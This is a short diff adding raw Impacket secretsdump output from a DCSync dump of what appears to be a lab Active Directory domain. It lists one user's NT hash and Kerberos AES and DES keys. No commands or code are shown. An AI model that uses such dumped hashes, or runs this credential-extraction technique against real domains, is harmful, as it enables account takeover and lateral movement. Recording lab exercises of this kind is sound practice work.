@@ -1,0 +1,10 @@
+Impacket v0.14.0.dev0 - Copyright Fortra, LLC and its affiliated companies 
+
+[*] Dumping Domain Credentials (domain\uid:rid:lmhash:nthash)
+[*] Using the DRSUAPI method to get NTDS.DIT secrets
+projectlab.aj.local\gopal:1111:aad3b435b51404eeaad3b435b51404ee:c87a64622a487061ab81e51cc711a34b:::
+[*] Kerberos keys grabbed
+projectlab.aj.local\gopal:aes256-cts-hmac-sha1-96:2cd8b256a53ea3c635e0c1c35302fa5a17d98f531e8da082d96cae2ec31d51aa
+projectlab.aj.local\gopal:aes128-cts-hmac-sha1-96:c2dbd0d3bbbf98e37a0a6bac0c2cd34b
+projectlab.aj.local\gopal:des-cbc-md5:9292ba1a1349612a
+[*] Cleaning up... 
